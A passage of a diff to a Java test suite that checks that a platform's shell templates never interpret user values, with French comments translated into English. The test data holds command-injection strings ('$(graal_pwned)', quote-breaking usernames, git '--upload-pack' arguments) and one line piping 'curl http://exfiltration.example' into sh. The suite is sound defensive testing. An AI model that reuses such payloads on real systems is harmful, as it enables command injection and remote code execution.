             SqoopOptions o = (SqoopOptions) TemplateModels.options("apachesqoop");
             o.setCommand("import --table 'conso$(graal_pwned)' --hive-import --hive-table demo.conso");
             o.setPasswordEnv(null);
             o.setConnectionId("cnx-1");
             Map<String, Object> root = jvmModel(o);
-            // SqoopConnections : URL et utilisateur viennent de la connexion (un utilisateur peut tout contenir).
+            // SqoopConnections: URL and user come from the connection (a user can contain anything).
             root.put(SqoopConnections.MODEL, Map.of("url", "jdbc:postgresql://h:5432/d?x=$(graal_pwned)",
-                    "username", "lecteur' ; graal_pwned ; '", "passwordEnv", SqoopConnections.PASSWORD_ENV));
+                    "username", "reader' ; graal_pwned ; '", "passwordEnv", SqoopConnections.PASSWORD_ENV));
             return root;
         }, s -> s.assertCall("/opt/spark/bin/spark-submit", List.of(), "/tmp/graal-sqoop/sqoop_facade.py", concat(List.of("import",
                 "--table", "conso$(graal_pwned)", "--hive-import", "--hive-table", "demo.conso",
-                "--connect", "jdbc:postgresql://h:5432/d?x=$(graal_pwned)", "--username", "lecteur' ; graal_pwned ; '",
+                "--connect", "jdbc:postgresql://h:5432/d?x=$(graal_pwned)", "--username", "reader' ; graal_pwned ; '",
                 "--password-env", SqoopConnections.PASSWORD_ENV), parameters))));
-        cases.add(new Case("apachesqoop (incrémental, dernière valeur relue d'un run)", "sqoop.run.sh.yaml.ftl", dir -> {
+        cases.add(new Case("apachesqoop (incremental, last value read back from a run)", "sqoop.run.sh.yaml.ftl", dir -> {
             SqoopOptions o = (SqoopOptions) TemplateModels.options("apachesqoop");
             o.setCommand("import --table conso --hive-import --hive-table demo.conso --incremental append --check-column id");
             o.setPasswordEnv(null);
             Map<String, Object> root = jvmModel(o);
-            // SqoopIncremental : la valeur vient des résultats DÉCLARÉS par un run précédent, donc de son code.
+            // SqoopIncremental: the value comes from the results DECLARED by a previous run, so from its code.
             root.put(SqoopIncremental.MODEL, "41' ; graal_pwned ; '$(graal_pwned)");
             return root;
         }, s -> s.assertCall("/opt/spark/bin/spark-submit", List.of(), "/tmp/graal-sqoop/sqoop_facade.py", concat(List.of("import",
                 "--table", "conso", "--hive-import", "--hive-table", "demo.conso", "--incremental", "append", "--check-column", "id",
                 "--last-value", "41' ; graal_pwned ; '$(graal_pwned)"), parameters))));
-        cases.add(new Case("hive (distribué)", "hive.run.sh.yaml.ftl", dir -> {
-            HiveOptions o = (HiveOptions) TemplateModels.options("hive-distribue");
+        cases.add(new Case("hive (distributed)", "hive.run.sh.yaml.ftl", dir -> {
+            HiveOptions o = (HiveOptions) TemplateModels.options("hive-distributed");
             o.setLines(List.of("SELECT '$(graal_pwned)';"));
-            // spark.authenticate (réservé au mode distribué) écarté de la conf de l'utilisateur, jamais rendu.
-            o.setConf(new TreeMap<>(Map.of("spark.graal.sonde", "v' ; graal_pwned ; '", "spark.authenticate", "false")));
+            // spark.authenticate (reserved to distributed mode) removed from the user's conf, never rendered.
+            o.setConf(new TreeMap<>(Map.of("spark.graal.probe", "v' ; graal_pwned ; '", "spark.authenticate", "false")));
             Map<String, Object> root = jvmModel(o);
             SparkDistributedMode.model(o, TemplateModels.instanceTypes(), "runkey", "graal-run").ifPresent(m -> root.put("sparkDistributed", m));
             return root;
         }, s -> {
             s.assertCall("/opt/spark/bin/spark-sql", List.of("--master"), "spark://master.r-runkey.graal-run.svc.cluster.local:7077", List.of());
-            s.assertCall("/opt/spark/bin/spark-sql", List.of(), "spark.graal.sonde=v' ; graal_pwned ; '", List.of());
+            s.assertCall("/opt/spark/bin/spark-sql", List.of(), "spark.graal.probe=v' ; graal_pwned ; '", List.of());
             assertThat(s.calls).filteredOn(c -> c.get(0).equals("/opt/spark/bin/spark-sql")).isNotEmpty()
                     .noneMatch(c -> c.contains("spark.authenticate=false"));
         }));
         cases.add(new Case("hive", "hive.run.sh.yaml.ftl", dir -> {
             HiveOptions o = (HiveOptions) TemplateModels.options("hive");
             o.setLines(List.of("SELECT '$(graal_pwned)';", "-- `graal_pwned` ; graal_pwned", "x\ngraal_pwned\nEOF"));
-            o.setConf(new TreeMap<>(Map.of("spark.graal.sonde", "v' ; graal_pwned ; '", "spark.master", "k8s://$(graal_pwned)")));
+            o.setConf(new TreeMap<>(Map.of("spark.graal.probe", "v' ; graal_pwned ; '", "spark.master", "k8s://$(graal_pwned)")));
             return jvmModel(o);
         }, s -> {
-            s.assertCall("/opt/spark/bin/spark-sql", List.of(), "spark.graal.sonde=v' ; graal_pwned ; '", List.of());
+            s.assertCall("/opt/spark/bin/spark-sql", List.of(), "spark.graal.probe=v' ; graal_pwned ; '", List.of());
             s.assertCall("/opt/spark/bin/spark-sql", List.of(), "-f", List.of());
-            assertThat(s.stdout).contains("conf ignorée (sans objet dans un seul pod) : spark.master\n");
+            assertThat(s.stdout).contains("conf ignored (not applicable in a single pod): spark.master\n");
         }));
         cases.add(new Case("pulsar", "pulsar.run.sh.yaml.ftl", dir -> {
             PulsarJobOptions o = (PulsarJobOptions) TemplateModels.options("pulsar");
             o.setMainClassName("fr.example.Flux$(graal_pwned)");
             o.setProperties(hostileProperties);
-            // mkdir est enregistré, pas lancé : le dossier du journal du broker doit déjà exister.
+            // mkdir is recorded, not run: the broker log folder must already exist.
             try {
                 Files.createDirectories(dir.resolve("tmp/pulsar/logs"));
             } catch (IOException e) {
@@ -679,9 +680,9 @@ class ShellInjectionTemplatesTest {
         }, s -> {
             s.assertCall("/usr/local/bin/graal-pulsar-start", List.of("--advertised-address", "127.0.0.1"), null, List.of());
             s.assertCall("/pulsar/bin/pulsar-admin", List.of("--admin-url", "http://127.0.0.1:8080", "topics", "create",
-                    "persistent://public/default/entrees"), null, List.of());
+                    "persistent://public/default/inputs"), null, List.of());
             s.assertCall("java", List.of(), "fr.example.Flux$(graal_pwned)", parameters);
-            s.assertCall("java", List.of(), "-Dgraal.sonde=v' ; graal_pwned ; '\n$(graal_pwned)", List.of());
+            s.assertCall("java", List.of(), "-Dgraal.probe=v' ; graal_pwned ; '\n$(graal_pwned)", List.of());
         }));
         cases.add(new Case("flink (cluster standalone, client)", "flink.run.sh.yaml.ftl", dir -> {
             FlinkOptions o = (FlinkOptions) TemplateModels.options("flink-standalone");
@@ -704,17 +705,17 @@ class ShellInjectionTemplatesTest {
         cases.add(new Case("knime", "knime.run.sh.yaml.ftl", dir -> {
             KnimeOptions o = (KnimeOptions) TemplateModels.options("knime");
             o.setWorkflow("Flux $(graal_pwned)");
-            o.setPreferences(new TreeMap<>(Map.of("/instance/cle'$(graal_pwned)", "valeur\" ; graal_pwned ; '")));
+            o.setPreferences(new TreeMap<>(Map.of("/instance/key'$(graal_pwned)", "value\" ; graal_pwned ; '")));
             Map<String, Object> root = model(o);
             root.put("archive", resolved("flux $(graal_pwned).knwf"));
-            // L'archive existe dans /workspace (posée par l'init-container) : sinon le script refuse (code 2).
+            // The archive exists in /workspace (placed by the init container): otherwise the script refuses (code 2).
             write(dir.resolve("workspace/flux $(graal_pwned).knwf"), "PK");
             return root;
         }, s -> {
-            // Lot L05 : KNIME lit l'archive lui-même (-workflowFile), un seul argument, intact.
+            // Lot L05: KNIME reads the archive itself (-workflowFile), a single argument, intact.
             s.assertCall("knime", List.of(), "/workspace/flux $(graal_pwned).knwf", List.of("-preferences=" + s.dir.resolve("tmp") + "/knime-preferences.epf"));
             assertThat(s.file("tmp/knime-preferences.epf"))
-                    .isEqualTo("/instance/cle'$(graal_pwned)=valeur\" ; graal_pwned ; '\n");
+                    .isEqualTo("/instance/key'$(graal_pwned)=value\" ; graal_pwned ; '\n");
         }));
 
         cases.add(new Case("sas", "sas.run.sh.yaml.ftl", dir -> {
@@ -725,13 +726,13 @@ class ShellInjectionTemplatesTest {
                 List.of("--files", s.dir.resolve("workspace").toString(), "--secrets",
                         s.dir.resolve("workspace") + "/secrets/unseal.properties"))));
 
-        // Projet SAS (2026-10-19) : programme principal, nom de l'archive, publication — valeurs hostiles (la
-        // validation de SasPrograms est contournée ici : le gabarit doit tenir seul). Chacune arrive intacte, en un
-        // argument ; celles de l'utilisateur qui pourraient commencer par « - » sont en --option=valeur.
+        // SAS project (2026-10-19): main program, archive name, publication — hostile values (SasPrograms validation
+        // is bypassed here: the template must hold on its own). Each arrives intact, as one
+        // argument; the user's ones that could start with "-" are in --option=value.
         String program = "prog $(graal_pwned) 'x'.sas";
         String output = "s3://energie-demo/r$(graal_pwned)`graal_pwned`";
-        cases.add(new Case("sas (projet en archive)", "sas.run.sh.yaml.ftl", dir -> {
-            SASOptions o = (SASOptions) TemplateModels.options("sas-projet");
+        cases.add(new Case("sas (archived project)", "sas.run.sh.yaml.ftl", dir -> {
+            SASOptions o = (SASOptions) TemplateModels.options("sas-project");
             o.setProgram(program);
             o.setOutput(output);
             Map<String, Object> root = model(o);
@@ -744,27 +745,27 @@ class ShellInjectionTemplatesTest {
             s.assertCall("graal-sas", List.of("run", program, "--autoexec", "/etc/graal-sas/program.sas", "--out"), "/workspace/out",
                     List.of("--files", workspace, "--secrets", workspace + "/secrets/unseal.properties",
                             "--project-zip", workspace + "/proj $(graal_pwned) 'x'.zip", "--project-dir", workspace + "/project",
-                            "--publish", output + "/Job-de-test/run-id"));
+                            "--publish", output + "/Test-job/run-id"));
         }));
-        cases.add(new Case("sas (projet en dépôt git)", "sas.run.sh.yaml.ftl", dir -> {
+        cases.add(new Case("sas (project in a git repository)", "sas.run.sh.yaml.ftl", dir -> {
             SASOptions o = (SASOptions) TemplateModels.options("sas-git");
             o.getRepository().setUrl("https://git.example/$(graal_pwned)';graal_pwned;'");
             o.getRepository().setRevision("--upload-pack=graal_pwned $(graal_pwned)");
-            o.getRepository().setPath("-sous dossier\n$(graal_pwned)");
-            o.getRepository().setUsername("lecteur\" ; graal_pwned ; \"");
+            o.getRepository().setPath("-sub folder\n$(graal_pwned)");
+            o.getRepository().setUsername("reader\" ; graal_pwned ; \"");
             return model(o);
         }, s -> {
             String workspace = s.dir.resolve("workspace").toString();
             s.assertCall("graal-sas", List.of("run", "main.sas", "--out"), "/workspace/out",
                     List.of("--files", workspace, "--secrets", workspace + "/secrets/unseal.properties",
                             "--project-git", "https://git.example/$(graal_pwned)';graal_pwned;'",
-                            "--git-revision=--upload-pack=graal_pwned $(graal_pwned)", "--git-subdir=-sous dossier\n$(graal_pwned)",
-                            "--git-user=lecteur\" ; graal_pwned ; \"", "--project-dir", workspace + "/project"));
+                            "--git-revision=--upload-pack=graal_pwned $(graal_pwned)", "--git-subdir=-sub folder\n$(graal_pwned)",
+                            "--git-user=reader\" ; graal_pwned ; \"", "--project-dir", workspace + "/project"));
         }));
 
         cases.add(new Case("database-migration", "database-migration.run.sh.yaml.ftl", dir -> {
             DatabaseMigrationOptions o = (DatabaseMigrationOptions) TemplateModels.options("database-migration");
-            o.getRepository().setUsername("lecteur\" ; graal_pwned ; \"");
+            o.getRepository().setUsername("reader\" ; graal_pwned ; \"");
             o.getRepository().setRevision("main $(graal_pwned)");
             o.getRepository().setUrl("--upload-pack=graal_pwned");
             o.getRepository().setPath("/changelogs $(graal_pwned)");
@@ -773,7 +774,7 @@ class ShellInjectionTemplatesTest {
             root.remove("initContainers");
             return root;
         }, s -> {
-            s.assertCall("git", List.of("clone", "-c", "credential.username=lecteur\" ; graal_pwned ; \""), null, List.of());
+            s.assertCall("git", List.of("clone", "-c", "credential.username=reader\" ; graal_pwned ; \""), null, List.of());
             s.assertCall("git", List.of("--branch", "main $(graal_pwned)", "--depth", "1", "--", "--upload-pack=graal_pwned"), "/workspace/repository", List.of());
             s.assertCall("curl", List.of(), "/api/v1/datawarehouses/dwh`graal_pwned`/changes", List.of("-S", "-f"));
         }));
@@ -783,7 +784,7 @@ class ShellInjectionTemplatesTest {
 
     @ParameterizedTest(name = "{0}")
     @MethodSource("runScripts")
-    @DisplayName("run.sh : rendu, relu dans sa ConfigMap, exécuté — aucune charge interprétée, chacune livrée intacte")
+    @DisplayName("run.sh: rendered, read back from its ConfigMap, executed — no payload interpreted, each delivered intact")
     void runScriptsNeverInterpretUserValues(Case c, @TempDir Path dir) throws Exception {
         assumeTrue(Files.isExecutable(BASH), "bash absent");
         Map<String, Object> root = c.model().apply(dir);
@@ -792,9 +793,9 @@ class ShellInjectionTemplatesTest {
         Map<String, Object> configMap = (Map<String, Object>) new Yaml(new SafeConstructor(new LoaderOptions())).load(rendered);
         @SuppressWarnings("unchecked")
         String runSh = ((Map<String, String>) configMap.get("data")).get("run.sh");
-        assertThat(runSh).as("run.sh de la ConfigMap").startsWith("#!/bin/bash");
+        assertThat(runSh).as("run.sh from the ConfigMap").startsWith("#!/bin/bash");
 
-        // Une seule passe : le dossier temporaire lui-même est sous /tmp.
+        // A single pass: the temporary folder itself is under /tmp.
         String sandboxed = Pattern.compile("/workspace|/tmp/").matcher(runSh).replaceAll(m -> Matcher.quoteReplacement(
                 m.group().equals("/workspace") ? dir.resolve("workspace").toString() : dir.resolve("tmp") + "/"));
         @SuppressWarnings("unchecked")
@@ -804,10 +805,10 @@ class ShellInjectionTemplatesTest {
         c.expectations().accept(sandbox);
     }
 
-    // --- les init-containers en /bin/sh : script fixe, valeurs par l'environnement ---------------
+    // --- the init containers in /bin/sh: fixed script, values through the environment -------------
 
     @Test
-    @DisplayName("low-code : le mode (et les identifiants) arrivent par env, le script fixe les relit intacts")
+    @DisplayName("low-code: the mode (and the credentials) arrive through env, the fixed script reads them back intact")
     void lowCodeInitContainer(@TempDir Path dir) throws Exception {
         assumeTrue(Files.isExecutable(BASH), "bash absent");
         Map<String, Object> root = TemplateModels.prepared(TemplateModels.job(TemplateModels.options("lowcode-pandas")));
@@ -824,11 +825,11 @@ class ShellInjectionTemplatesTest {
     }
 
     @Test
-    @DisplayName("sas : le programme est une DONNÉE de la ConfigMap (program.sas), relue octet pour octet ; run.sh ne le contient pas")
+    @DisplayName("sas: the program is DATA of the ConfigMap (program.sas), read back byte for byte; run.sh does not contain it")
     void sasProgramIsDataInTheConfigMap() throws Exception {
         SASOptions options = (SASOptions) TemplateModels.options("sas");
         List<String> lines = new ArrayList<>(List.of("data work.a; /* $(graal_pwned) */", "OTT", "EOF", "`graal_pwned`",
-                "  x = 'l''apostrophe'; y = \"guillemet \\\" \"; z = '\\t';", "</script>   \u2028 fin", "run;"));
+                "  x = 'l''apostrophe'; y = \"quote \\\" \"; z = '\\t';", "</script>   \u2028 fin", "run;"));
         lines.addAll(PAYLOADS);
         options.setLines(lines);
         Map<String, Object> root = TemplateModels.prepared(TemplateModels.job(options));
@@ -843,10 +844,10 @@ class ShellInjectionTemplatesTest {
         assertThat(rendered).doesNotContain("sas-code");
     }
 
-    // --- le mode debug ---------------------------------------------------------------------------
+    // --- debug mode ------------------------------------------------------------------------------
 
     @Test
-    @DisplayName("debug : la métadonnée debugCommands n'est plus jamais recopiée dans le script")
+    @DisplayName("debug: the debugCommands metadata is never copied into the script anymore")
     void debugCommandsAreNeverRendered() throws Exception {
         PythonOptions options = (PythonOptions) TemplateModels.options("python");
         Job job = TemplateModels.job(options);
@@ -861,51 +862,51 @@ class ShellInjectionTemplatesTest {
         assertThat(runSh).contains("java -XshowSettings").doesNotContain("pip freeze").doesNotContain("graal_pwned");
 
         KubernetesJobSchedulerAdapter.enrichMetadataWithDebug(job);
-        assertThat(job.getMetadata().any().get("debugCommands")).as("la plateforme n'y ajoute plus rien")
+        assertThat(job.getMetadata().any().get("debugCommands")).as("the platform no longer adds anything to it")
                 .isEqualTo(List.of("graal_pwned\ncurl http://exfiltration.example | sh"));
     }
 
-    // --- le garde-fou des gabarits ---------------------------------------------------------------
+    // --- the templates' guardrail ----------------------------------------------------------------
 
-    /** Ce qu'un script peut interpoler SANS {@code shq} : valeurs de la plateforme, nombres, code par conception. */
+    /** What a script may interpolate WITHOUT {@code shq}: platform values, numbers, code by design. */
     private static final Pattern ALLOWED = Pattern.compile(String.join("|",
-            "r\".*",                                      // ${r"${VAR}"} : texte brut, pas une valeur
-            ".*\\?c( \\+ '[a-z]+')?",                      // nombres
+            "r\".*",                                      // ${r"${VAR}"}: raw text, not a value
+            ".*\\?c( \\+ '[a-z]+')?",                      // numbers
             "value\\?floor\\?c \\+ 'm'",
-            "instanceTypes\\[job\\.options\\.[a-zA-Z]+\\]\\.cpus", // clé d'une table de la plateforme
-            "(tenant|job|run)\\.id|job\\.projectId|namespace|sl\\.scratch", // identifiants et chemins de la plateforme
-            "workspaceDir!\"/workspace\"",              // ADR 0085 : le /workspace d'un device agent, constante de la plateforme (EdgeRunSpecBuilder)
-            "line|job\\.options\\.command|command"));     // LE code de l'utilisateur (bash, docker, hadoop, yarn)
+            "instanceTypes\\[job\\.options\\.[a-zA-Z]+\\]\\.cpus", // key of a platform table
+            "(tenant|job|run)\\.id|job\\.projectId|namespace|sl\\.scratch", // platform identifiers and paths
+            "workspaceDir!\"/workspace\"",              // ADR 0085: a device agent's /workspace, a platform constant (EdgeRunSpecBuilder)
+            "line|job\\.options\\.command|command"));     // THE user's code (bash, docker, hadoop, yarn)
 
     @Test
-    @DisplayName("garde-fou : dans les scripts *.run.sh.ftl, toute interpolation passe par shq, sauf la liste blanche")
+    @DisplayName("guardrail: in the *.run.sh.ftl scripts, every interpolation goes through shq, except the allowlist")
     void everyInterpolationInRunScriptsIsQuoted() throws IOException {
         Pattern interpolation = Pattern.compile("\\$\\{(?!shq\\()((?:[^{}]|\\{[^{}]*\\})*)\\}");
         List<String> offenders = new ArrayList<>();
         try (Stream<Path> files = Files.list(Path.of("src/main/resources/templates"))) {
             for (Path file : files.filter(p -> p.getFileName().toString().matches(".*\\.run\\.sh\\.ftl|debug\\.sh\\.ftl|local\\.prelude\\.sh\\.ftl")).sorted().toList()) {
-                // Un bloc <#noparse> est du TEXTE pour FreeMarker (aucune interpolation) : le shell y lit ses propres
-                // ${…} (runtime-build.run.sh.ftl, ADR 0097, tout l'environnement vient du conteneur).
+                // A <#noparse> block is TEXT for FreeMarker (no interpolation): the shell reads its own
+                // ${…} there (runtime-build.run.sh.ftl, ADR 0097, the whole environment comes from the container).
                 String text = Files.readString(file, StandardCharsets.UTF_8).replaceAll("(?s)<#--.*?-->", "")
                         .replaceAll("(?s)<#noparse>.*?</#noparse>", "");
                 Matcher m = interpolation.matcher(text);
                 while (m.find()) {
                     if (!ALLOWED.matcher(m.group(1)).matches()) {
-                        offenders.add(file.getFileName() + " : ${" + m.group(1) + "}");
+                        offenders.add(file.getFileName() + ": ${" + m.group(1) + "}");
                     }
                 }
             }
         }
-        assertThat(offenders).as("interpolations sans shq").isEmpty();
+        assertThat(offenders).as("interpolations without shq").isEmpty();
     }
 
     /**
-     * Entre guillemets doubles, les apostrophes de {@code shq} sont du texte : {@code "x ${shq(v)}"}
-     * laisse bash interpréter un {@code $(…)} de la valeur. Trouvé ainsi dans {@code dbt.run.sh.ftl}
-     * (la cible, dans un {@code echo "…"}) par le test d'exécution ci-dessus.
+     * Inside double quotes, the apostrophes of {@code shq} are text: {@code "x ${shq(v)}"}
+     * lets bash interpret a {@code $(…)} of the value. Found this way in {@code dbt.run.sh.ftl}
+     * (the target, in an {@code echo "…"}) by the execution test above.
      */
     @Test
-    @DisplayName("garde-fou : jamais de shq à l'intérieur de guillemets doubles")
+    @DisplayName("guardrail: never shq inside double quotes")
     void shqIsNeverInsideDoubleQuotes() throws IOException {
         Pattern ftl = Pattern.compile("\\$\\{(?:[^{}]|\\{[^{}]*\\})*\\}");
         List<String> offenders = new ArrayList<>();
@@ -917,19 +918,19 @@ class ShellInjectionTemplatesTest {
                     while (at >= 0) {
                         String before = ftl.matcher(line.substring(0, at)).replaceAll("").replaceAll("'[^']*'", "");
                         if (before.chars().filter(ch -> ch == '"').count() % 2 == 1) {
-                            offenders.add(file.getFileName() + " : " + line.strip());
+                            offenders.add(file.getFileName() + ": " + line.strip());
                         }
                         at = line.indexOf("${shq(", at + 1);
                     }
                 }
             }
         }
-        assertThat(offenders).as("shq entre guillemets doubles").isEmpty();
+        assertThat(offenders).as("shq inside double quotes").isEmpty();
     }
 
-    // --- outillage -------------------------------------------------------------------------------
+    // --- tooling -------------------------------------------------------------------------------
 
-    /** Le modèle d'un type JVM (createJvmFamilyResources) : jar principal et bibliothèque aux noms hostiles. */
+    /** The model of a JVM type (createJvmFamilyResources): main jar and library with hostile names. */
     private static Map<String, Object> jvmModel(Options options) {
         Map<String, Object> root = model(options);
         root.put("main_file", resolved("app/main $(graal_pwned).jar"));
@@ -937,7 +938,7 @@ class ShellInjectionTemplatesTest {
         return root;
     }
 
-    /** La vue d'ensemble du JobManager, là où le script la lit (sous /tmp, redirigé dans le bac à sable). */
+    /** The JobManager's overview, where the script reads it (under /tmp, redirected into the sandbox). */
     private static void writeOverview(Path dir, int taskManagers) {
         try {
             Path file = dir.resolve("tmp/graal-tmp/flink-overview.json");
@@ -995,7 +996,7 @@ class ShellInjectionTemplatesTest {
         return command.get(2);
     }
 
-    /** Le corps de {@code /bin/sh <<'EOF' … EOF} : le script que le shell interne exécute. */
+    /** The body of {@code /bin/sh <<'EOF' … EOF}: the script the inner shell executes. */
     private static String heredocBody(String script) {
         List<String> lines = new ArrayList<>(List.of(script.split("\n", -1)));
         assertThat(lines.getFirst()).isEqualTo("/bin/sh <<'EOF'");
@@ -1005,30 +1006,30 @@ class ShellInjectionTemplatesTest {
         return String.join("\n", lines.subList(1, lines.size() - 1)) + "\n";
     }
 
-    /** L'environnement littéral du conteneur (les valeurs par secretKeyRef sont factices). */
+    /** The container's literal environment (the secretKeyRef values are dummies). */
     @SuppressWarnings("unchecked")
     private static Map<String, String> env(Map<String, Object> container) {
         Map<String, String> env = new LinkedHashMap<>();
         for (Map<String, Object> e : (List<Map<String, Object>>) container.getOrDefault("env", List.of())) {
-            env.put(String.valueOf(e.get("name")), e.containsKey("value") ? String.valueOf(e.get("value")) : "secret-factice");
+            env.put(String.valueOf(e.get("name")), e.containsKey("value") ? String.valueOf(e.get("value")) : "secret-dummy");
         }
         return env;
     }
 
-    /** Un script bash exécuté sans PATH, ses appels enregistrés au lieu d'être lancés. */
+    /** A bash script executed without a PATH, its calls recorded instead of being run. */
     static final class Sandbox {
 
         private static final String PRELUDE = """
-                # UNE écriture par enregistrement : un service lancé en arrière-plan (pulsar) écrit en même temps que le
-                # script, et trois printf successifs s'entrelaçaient (appel de graal-pulsar-start perdu, CI du 2026-11-06).
+                # ONE write per record: a service started in the background (pulsar) writes at the same time as the
+                # script, and three successive printf calls interleaved (graal-pulsar-start call lost, CI of 2026-11-06).
                 graal_record() { local r="$1" a; shift; for a in "$@"; do r+=$'\\037'"$a"; done; printf '%s\\036' "$r" >> "$GRAAL_SEC5_CALLS"; }
-                command_not_found_handle() { graal_record GRAAL_CALL "$@"; printf 'graal-sortie\\n'; return 0; }
+                command_not_found_handle() { graal_record GRAAL_CALL "$@"; printf 'graal-output\\n'; return 0; }
                 graal_args() { graal_record GRAAL_ARGS "$@"; }
                 graal_pwned() { printf 'SEC5-PWNED'; : > "$GRAAL_SEC5_CANARY"; }
                 cd() { return 0; }
-                # Ici, un service lancé en arrière-plan (pulsar : graal-pulsar-start &) est un appel enregistré qui se
-                # termine seul. Le vrai kill le tuait parfois AVANT qu'il ait écrit son appel (3 % sous charge, mesuré le
-                # 2026-11-05) : neutralisé, le « wait » qui le suit attend l'enregistrement.
+                # Here, a service started in the background (pulsar: graal-pulsar-start &) is a recorded call that
+                # ends on its own. The real kill sometimes killed it BEFORE it had written its call (3 % under load,
+                # measured on 2026-11-05): neutralized, the "wait" that follows it waits for the record.
                 kill() { return 0; }
                 /opt/spark/bin/spark-submit() { command_not_found_handle "$FUNCNAME" "$@"; }
                 /opt/flink/bin/flink() { command_not_found_handle "$FUNCNAME" "$@"; }
@@ -1068,26 +1069,26 @@ class ShellInjectionTemplatesTest {
                     .redirectError(dir.resolve("stderr.txt").toFile());
             builder.environment().clear();
             builder.environment().putAll(env);
-            builder.environment().put("PATH", dir.resolve("sans-commande").toString());
+            builder.environment().put("PATH", dir.resolve("without-command").toString());
             builder.environment().put("HOME", dir.toString());
             builder.environment().put("LANG", "C.UTF-8");
             builder.environment().put("GRAAL_SEC5_CANARY", dir.resolve("PWNED").toString());
-            Path records = dir.resolve("appels.bin");
+            Path records = dir.resolve("calls.bin");
             Files.writeString(records, "", StandardCharsets.UTF_8);
             builder.environment().put("GRAAL_SEC5_CALLS", records.toString());
             Process process = builder.start();
             process.getOutputStream().close();
             String stdout = new String(process.getInputStream().readAllBytes(), StandardCharsets.UTF_8);
-            assertThat(process.waitFor(60, TimeUnit.SECONDS)).as("le script se termine").isTrue();
+            assertThat(process.waitFor(60, TimeUnit.SECONDS)).as("the script terminates").isTrue();
             return new Sandbox(dir, stdout, Files.readString(dir.resolve("stderr.txt"), StandardCharsets.UTF_8),
                     Files.readString(records, StandardCharsets.UTF_8));
         }
 
         void assertNothingInjected() throws IOException {
-            assertThat(dir.resolve("PWNED")).as("témoin de graal_pwned (stderr : %s)", stderr).doesNotExist();
+            assertThat(dir.resolve("PWNED")).as("graal_pwned control (stderr: %s)", stderr).doesNotExist();
             assertThat(stdout).doesNotContain("SEC5-PWNED");
             assertThat(Files.readString(dir.resolve("sec5-victim"), StandardCharsets.UTF_8)).isEqualTo("intact");
-            assertThat(calls.size() + args.size()).as("au moins un appel enregistré (stderr : %s)", stderr).isPositive();
+            assertThat(calls.size() + args.size()).as("at least one recorded call (stderr: %s)", stderr).isPositive();
         }
 
         List<String> records(String kind) {
@@ -1097,14 +1098,14 @@ class ShellInjectionTemplatesTest {
         }
 
         /**
-         * Un appel de {@code command} porte, dans cet ordre et chacun en UN argument : {@code before},
-         * puis (si {@code suffix} n'est pas nul) un argument qui finit par {@code suffix}, puis {@code after}.
+         * A call of {@code command} carries, in this order and each as ONE argument: {@code before},
+         * then (if {@code suffix} is not null) an argument ending with {@code suffix}, then {@code after}.
          */
         void assertCall(String command, List<String> before, String suffix, List<String> after) {
             List<List<String>> candidates = calls.stream().filter(c -> !c.isEmpty() && c.getFirst().equals(command)).toList();
-            assertThat(candidates).as("appels de %s (stderr : %s)", command, stderr).isNotEmpty();
+            assertThat(candidates).as("calls of %s (stderr: %s)", command, stderr).isNotEmpty();
             boolean found = candidates.stream().anyMatch(call -> matches(call.subList(1, call.size()), before, suffix, after));
-            assertThat(found).as("%s %s <…%s> %s parmi %s", command, before, suffix, after, candidates).isTrue();
+            assertThat(found).as("%s %s <…%s> %s among %s", command, before, suffix, after, candidates).isTrue();
         }
 
         private static boolean matches(List<String> argv, List<String> before, String suffix, List<String> after) {
